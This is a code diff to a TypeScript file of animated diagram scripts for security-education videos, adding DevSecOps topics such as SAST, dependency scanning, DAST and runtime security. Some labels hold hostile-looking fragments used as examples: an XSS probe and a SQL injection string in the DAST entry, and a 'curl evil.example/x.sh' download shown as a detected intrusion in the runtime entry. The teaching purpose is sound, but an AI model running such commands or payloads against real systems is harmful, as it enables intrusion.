@@ -1,3 +1,5 @@
+import { lessonPacks } from './lessons';
+
 /**
  * Animated diagram scripts for the topic videos, keyed by topic name.
  *
@@ -18,7 +20,7 @@ export interface TopicVideo {
   steps: VideoStep[];
 }
 
-export const topicVideos: Record<string, TopicVideo> = {
+const coreEntries: Record<string, TopicVideo> = {
   // ───────────── Protocols ─────────────
   'HTTP / HTTPS': {
     cast: ['Browser', 'DNS', 'shop.com :443'],
@@ -418,6 +420,116 @@ export const topicVideos: Record<string, TopicVideo> = {
       ['Public key in the cert; private stays', [0, 1, 'public key → CSR → cert'], [0, 'private never leaves the HSM']],
       ['Prove ownership in TLS', [2, 0, 'handshake transcript'], [0, 'sign with private key'], [0, 2, 'CertificateVerify ✓']],
       ['Exposed? Revoke + replace', [0, '!key found in a git repo'], [1, 'revoke old cert'], [0, 'new key → new cert → deploy']],
+    ],
+  },
+
+  // ───────────── DevSecOps ─────────────
+  'Shift Left': {
+    cast: ['Developer', 'Pull request', 'CI pipeline', 'Production'],
+    steps: [
+      ['Agree on the rules', [2, 'block: critical CVEs, leaked secrets'], [2, 'warn: medium findings']],
+      ['Fast checks on every PR', [0, 1, 'feat: payment export'], [1, 2, 'run SAST + secrets + SCA'], [2, 1, '!lodash 4.17.15 · CVE-2020-8203']],
+      ['Deeper checks before release', [0, 1, 'bump lodash → 4.17.21'], [2, 'DAST on staging · 12 min'], [2, 3, 'release v2.4 ✓']],
+      ['Measure, then move earlier', [2, 'fixed in PR: 41 · in prod: 2'], [0, 'IDE plugin flags issues while typing']],
+    ],
+  },
+  'Threat Modeling': {
+    cast: ['Team', 'Diagram', 'Risk list', 'Backlog'],
+    steps: [
+      ['Draw the system', [0, 1, 'browser → API → S3 uploads'], [1, 'trust boundary: internet ↔ API']],
+      ['Ask what could go wrong', [0, 2, 'spoofing: stolen session'], [0, 2, 'tampering: malicious file'], [0, 2, 'denial: 5 GB uploads']],
+      ['Rank by risk', [2, 'malicious file: HIGH'], [2, 'huge uploads: MEDIUM']],
+      ['Turn fixes into work', [2, 3, 'SEC-12 malware scan on upload'], [2, 3, 'SEC-13 max 25 MB'], [0, 'review again on redesign']],
+    ],
+  },
+  'SAST (Static Code Scanning)': {
+    cast: ['Developer', 'Semgrep', 'Pull request'],
+    steps: [
+      ['Scan on every change', [0, 2, 'push: orders.py'], [2, 1, 'scan changed files']],
+      ['Follow the data', [1, 'request.args["id"]'], [1, '→ f"SELECT … WHERE id={id}"'], [1, '!SQL injection path']],
+      ['Report the finding', [1, 2, '!HIGH · orders.py:42 · CWE-89']],
+      ['Fix and pass', [0, 2, 'cursor.execute(sql, (id,))'], [1, 2, '0 findings ✓']],
+    ],
+  },
+  'Dependency Scanning (SCA)': {
+    cast: ['package-lock', 'Scanner', 'CVE database', 'Bot'],
+    steps: [
+      ['List every library', [0, 1, '1,284 packages (38 direct)'], [1, 'includes deps of deps']],
+      ['Check for known holes', [1, 2, 'log4j-core 2.14.1?'], [2, 1, '!CVE-2021-44228 · CVSS 10.0']],
+      ['Report the fix', [1, 'fixed in 2.17.1'], [1, 'used by 6 services']],
+      ['Upgrade automatically', [3, 'PR: bump log4j-core → 2.17.1'], [1, 3, 'tests pass ✓'], [3, 'merged + deployed']],
+    ],
+  },
+  'Secrets Scanning': {
+    cast: ['Developer', 'gitleaks', 'GitHub', 'Vault'],
+    steps: [
+      ['Check before commit', [0, 1, 'git commit -m "export job"'], [1, 'pre-commit hook runs']],
+      ['Spot what looks like a key', [1, 'config.py:7 AKIA… (AWS key)'], [1, 'high-entropy string']],
+      ['Stop it leaving', [1, 0, '!commit blocked'], [2, 'push protection on too']],
+      ['Leaked? Rotate it', [0, 'revoke old key in IAM'], [0, 3, 'store the new key'], [3, 0, 'app reads it at runtime ✓']],
+    ],
+  },
+  'Container Image Scanning': {
+    cast: ['CI build', 'Trivy', 'Registry', 'Kubernetes'],
+    steps: [
+      ['Build the image', [0, 'docker build -t shop/api:1.8']],
+      ['Look inside', [0, 1, 'scan shop/api:1.8'], [1, 'debian 11 · 214 packages'], [1, 'python 3.9 · 63 libs']],
+      ['Fail on critical', [1, 0, '!CRITICAL openssl CVE'], [0, 'base → python:3.12-slim'], [1, 0, '0 critical ✓']],
+      ['Keep re-scanning', [0, 2, 'push shop/api:1.9'], [2, 'nightly re-scan'], [3, 2, 'pull scanned images only']],
+    ],
+  },
+  'SBOM (Software Bill of Materials)': {
+    cast: ['CI build', 'Syft', 'Registry', 'Security team'],
+    steps: [
+      ['Generate the list', [0, 1, 'image shop/api:1.9'], [1, '277 components + licences']],
+      ['Store it with the image', [1, 2, 'sbom.cdx.json attached'], [2, 'format: CycloneDX']],
+      ['Collect them all', [2, 3, '140 apps · 140 SBOMs']],
+      ['Search when news breaks', [3, 'new CVE in xz-utils 5.6.0'], [3, 2, 'who has xz 5.6.0?'], [2, 3, '3 apps · owners notified']],
+    ],
+  },
+  'Image Signing & Provenance': {
+    cast: ['Pipeline', 'Cosign', 'Registry', 'Cluster'],
+    steps: [
+      ['Build and sign', [0, 'build shop/api@sha256:9f2c…'], [0, 1, 'sign (keyless, OIDC)']],
+      ['Record how it was built', [1, 'repo · commit 4e1a · run #812'], [1, 'SLSA provenance']],
+      ['Store with the image', [1, 2, 'signature + attestation']],
+      ['Verify before running', [3, 2, 'verify shop/api@sha256:9f2c'], [2, 3, 'signed by our pipeline ✓'], [3, '!unsigned image → rejected']],
+    ],
+  },
+  'Policy as Code': {
+    cast: ['Terraform plan', 'OPA', 'Pipeline', 'Kyverno'],
+    steps: [
+      ['Write the rule', [1, 'deny: bucket.public == true'], [1, 'deny: runAsRoot == true']],
+      ['Keep rules in Git', [1, 'policies/ reviewed in PRs']],
+      ['Check before creating', [0, 1, 'aws_s3_bucket.reports (public)'], [1, 2, '!deny: buckets must be private'], [2, 'apply blocked']],
+      ['Check the live system too', [3, '!pod runs as root → rejected'], [3, 'audit: 0 violations ✓']],
+    ],
+  },
+  'DAST (Dynamic Testing)': {
+    cast: ['ZAP scanner', 'staging.shop.com', 'Report'],
+    steps: [
+      ['Test a running copy', [1, 'deploy build #812 to staging']],
+      ['Find every page and API', [0, 1, 'crawl /, /search, /api/*'], [0, '146 URLs · 22 forms']],
+      ['Send tricky inputs', [0, 1, 'GET /search?q=<script>'], [1, 0, '!script echoed into page'], [0, 1, "id=1' OR '1'='1"], [1, 0, '400 rejected ✓']],
+      ['Report and re-test', [0, 2, '!HIGH reflected XSS /search'], [2, 'fix: encode output'], [0, 2, 're-test passed ✓']],
+    ],
+  },
+  'Least Privilege': {
+    cast: ['Lambda', 'IAM role', 'S3 reports', 'DynamoDB'],
+    steps: [
+      ['Start with nothing', [1, 'role report-reader · 0 permissions']],
+      ['Add exactly what is needed', [1, 'allow s3:GetObject'], [1, 'on reports/* only']],
+      ['Short-lived credentials', [0, 1, 'assume role'], [1, 0, 'creds valid 1 h']],
+      ['Small blast radius', [0, 2, 'read report.csv ✓'], [0, 3, '!DeleteTable → AccessDenied'], [1, 'unused perms reviewed monthly']],
+    ],
+  },
+  'Runtime Security': {
+    cast: ['web pod', 'Falco agent', 'On-call / SIEM'],
+    steps: [
+      ['Watch what containers do', [1, 'watching syscalls on node-3'], [0, 'normal: python on :8080']],
+      ['Compare with rules', [1, 'rule: no shell in web pods']],
+      ['Something strange', [0, '!/bin/sh started'], [0, '!curl evil.example/x.sh'], [1, 2, '!CRITICAL shell in web pod']],
+      ['Contain and investigate', [2, 0, 'isolate pod (network policy)'], [2, 'snapshot for forensics'], [2, 'incident opened']],
     ],
   },
 
@@ -1135,3 +1247,5 @@ export const topicVideos: Record<string, TopicVideo> = {
     ],
   },
 };
+
+export const topicVideos: Record<string, TopicVideo> = Object.assign({}, coreEntries, ...lessonPacks.map((p) => p.videos));
